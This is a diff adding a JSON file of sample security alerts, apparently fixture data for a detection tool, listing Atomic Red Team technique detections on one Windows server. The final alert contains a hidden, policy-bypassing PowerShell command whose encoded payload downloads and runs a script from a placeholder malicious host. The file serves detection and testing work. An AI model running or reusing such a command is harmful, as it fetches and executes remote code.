@@ -1,0 +1,267 @@
+[
+  {
+    "id": "atomic-t1070-001-1791181389",
+    "timestamp": "2026-10-05T06:23:09.523575+00:00",
+    "agent": {
+      "id": "001",
+      "name": "WIN-SRV-PROD01",
+      "ip": "192.168.1.105"
+    },
+    "rule": {
+      "id": "100201",
+      "level": 12,
+      "severity": "High",
+      "category": "Defense Evasion",
+      "description": "[Defense Evasion] Clear Windows Event Logs (T1070.001)",
+      "mitre": {
+        "id": [
+          "T1070.001"
+        ]
+      }
+    }
+  },
+  {
+    "id": "atomic-t1078-1791123626",
+    "timestamp": "2026-10-04T14:20:26.752721+00:00",
+    "agent": {
+      "id": "001",
+      "name": "WIN-SRV-PROD01",
+      "ip": "192.168.1.105"
+    },
+    "rule": {
+      "id": "100201",
+      "level": 10,
+      "severity": "High",
+      "category": "Account Compromise",
+      "description": "[Account Compromise] Valid Accounts Abuse (T1078)",
+      "mitre": {
+        "id": [
+          "T1078"
+        ]
+      }
+    }
+  },
+  {
+    "id": "atomic-t1078-1791031968",
+    "timestamp": "2026-10-03T12:52:48.883266+00:00",
+    "agent": {
+      "id": "001",
+      "name": "WIN-SRV-PROD01",
+      "ip": "192.168.1.105"
+    },
+    "rule": {
+      "id": "100201",
+      "level": 10,
+      "severity": "High",
+      "category": "Account Compromise",
+      "description": "[Account Compromise] Valid Accounts Abuse (T1078)",
+      "mitre": {
+        "id": [
+          "T1078"
+        ]
+      }
+    }
+  },
+  {
+    "id": "atomic-t1204.002-1791031628",
+    "timestamp": "2026-10-03T12:47:08.524820+00:00",
+    "agent": {
+      "id": "001",
+      "name": "WIN-SRV-PROD01",
+      "ip": "192.168.1.105"
+    },
+    "rule": {
+      "id": "100201",
+      "level": 8,
+      "severity": "Medium",
+      "description": "Atomic Red Team: Technique T1204.002 (T1204.002)",
+      "mitre": {
+        "id": [
+          "T1204.002"
+        ]
+      }
+    }
+  },
+  {
+    "id": "atomic-t1486-1791031579",
+    "timestamp": "2026-10-03T12:46:19.573395+00:00",
+    "agent": {
+      "id": "001",
+      "name": "WIN-SRV-PROD01",
+      "ip": "192.168.1.105"
+    },
+    "rule": {
+      "id": "100201",
+      "level": 8,
+      "severity": "Medium",
+      "description": "Atomic Red Team: Technique T1486 (T1486)",
+      "mitre": {
+        "id": [
+          "T1486"
+        ]
+      }
+    }
+  },
+  {
+    "id": "atomic-t1082-1791011193",
+    "timestamp": "2026-10-03T07:06:33.847665+00:00",
+    "agent": {
+      "id": "001",
+      "name": "WIN-SRV-PROD01",
+      "ip": "192.168.1.105"
+    },
+    "rule": {
+      "id": "100201",
+      "level": 6,
+      "severity": "Medium",
+      "description": "Atomic Red Team: System Information Discovery (T1082)",
+      "mitre": {
+        "id": [
+          "T1082"
+        ]
+      }
+    }
+  },
+  {
+    "id": "atomic-t1003-1791011150",
+    "timestamp": "2026-10-03T07:05:50.783469+00:00",
+    "agent": {
+      "id": "001",
+      "name": "WIN-SRV-PROD01",
+      "ip": "192.168.1.105"
+    },
+    "rule": {
+      "id": "100201",
+      "level": 14,
+      "severity": "Critical",
+      "description": "Atomic Red Team: OS Credential Dumping (T1003)",
+      "mitre": {
+        "id": [
+          "T1003"
+        ]
+      }
+    }
+  },
+  {
+    "id": "atomic-t1059.001-1791011142",
+    "timestamp": "2026-10-03T07:05:42.796454+00:00",
+    "agent": {
+      "id": "001",
+      "name": "WIN-SRV-PROD01",
+      "ip": "192.168.1.105"
+    },
+    "rule": {
+      "id": "100201",
+      "level": 12,
+      "severity": "High",
+      "description": "Atomic Red Team: PowerShell Script Execution (T1059.001)",
+      "mitre": {
+        "id": [
+          "T1059.001"
+        ]
+      }
+    }
+  },
+  {
+    "id": "atomic-t1082-1791011135",
+    "timestamp": "2026-10-03T07:05:35.259497+00:00",
+    "agent": {
+      "id": "001",
+      "name": "WIN-SRV-PROD01",
+      "ip": "192.168.1.105"
+    },
+    "rule": {
+      "id": "100201",
+      "level": 6,
+      "severity": "Medium",
+      "description": "Atomic Red Team: System Information Discovery (T1082)",
+      "mitre": {
+        "id": [
+          "T1082"
+        ]
+      }
+    }
+  },
+  {
+    "id": "atomic-t1082-1791010859",
+    "timestamp": "2026-10-03T07:00:59.625892+00:00",
+    "agent": {
+      "id": "001",
+      "name": "WIN-SRV-PROD01",
+      "ip": "192.168.1.105"
+    },
+    "rule": {
+      "id": "100201",
+      "level": 12,
+      "description": "Atomic Red Team: System Information Discovery (T1082)",
+      "mitre": {
+        "id": [
+          "T1082"
+        ]
+      }
+    }
+  },
+  {
+    "id": "atomic-t1059.001-1791010841",
+    "timestamp": "2026-10-03T07:00:41.505135+00:00",
+    "agent": {
+      "id": "001",
+      "name": "WIN-SRV-PROD01",
+      "ip": "192.168.1.105"
+    },
+    "rule": {
+      "id": "100201",
+      "level": 12,
+      "description": "Atomic Red Team: PowerShell Script Execution (T1059.001)",
+      "mitre": {
+        "id": [
+          "T1059.001"
+        ]
+      }
+    }
+  },
+  {
+    "id": "wazuh-alert-91024",
+    "timestamp": "2026-10-02T14:35:10.000Z",
+    "agent": {
+      "id": "001",
+      "name": "WIN-SRV-PROD01",
+      "ip": "192.168.1.105"
+    },
+    "manager": {
+      "name": "wazuh.manager"
+    },
+    "rule": {
+      "id": "92026",
+      "level": 12,
+      "description": "Suspicious PowerShell invocation with hidden window and encoded payload",
+      "mitre": {
+        "id": [
+          "T1059.001"
+        ],
+        "tactic": [
+          "Execution"
+        ],
+        "technique": [
+          "PowerShell"
+        ]
+      },
+      "groups": [
+        "sysmon",
+        "windows",
+        "attack.execution"
+      ]
+    },
+    "data": {
+      "win": {
+        "eventdata": {
+          "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+          "commandLine": "powershell.exe -NoP -NonI -W Hidden -Exec Bypass -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AbQBhAGwAaQBjAGkAbwB1AHMALgBsAG8AYwBhAGwALwBwAGEAeQBsAG8AYQBkAC4AcABzADEAJwApAA==",
+          "parentImage": "C:\\Windows\\explorer.exe",
+          "user": "DOMAIN\\Administrator"
+        }
+      }
+    },
+    "location": "EventChannel"
+  }
+]
